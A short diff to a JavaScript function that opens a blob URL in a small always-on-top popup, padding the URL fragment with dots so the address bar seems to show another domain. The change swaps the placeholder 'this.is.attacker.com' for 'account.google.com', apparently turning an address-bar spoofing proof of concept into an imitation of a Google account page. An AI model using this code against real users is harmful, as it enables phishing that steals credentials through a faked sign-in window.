@@ -10,7 +10,7 @@ function redirectBlob() {
     const blobURL = URL.createObjectURL(blob);
 
     window.open(
-        blobURL + '#' + '.'.repeat(300) + 'this.is.attacker.com',
+        blobURL + '#' + '.'.repeat(100) + 'account.google.com',
         '',
         'alwaysontop,width=340,height=480'
     );
